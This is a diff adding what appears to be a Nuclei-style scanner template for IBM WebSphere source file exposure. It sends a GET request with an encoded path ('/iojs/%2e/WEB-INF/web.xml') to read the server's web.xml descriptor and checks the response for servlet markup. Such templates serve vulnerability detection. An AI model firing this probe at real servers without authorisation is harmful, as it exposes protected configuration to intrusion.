@@ -1,0 +1,28 @@
+id: ibm-websphere-xml
+info:
+  name: IBM WebSphere Application - Source File Exposure
+  severity: medium
+  tags:
+  - ibm
+  - websphere
+  - exposure
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/iojs/%2e/WEB-INF/web.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - </web-app>
+    - <servlet>
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - websphere
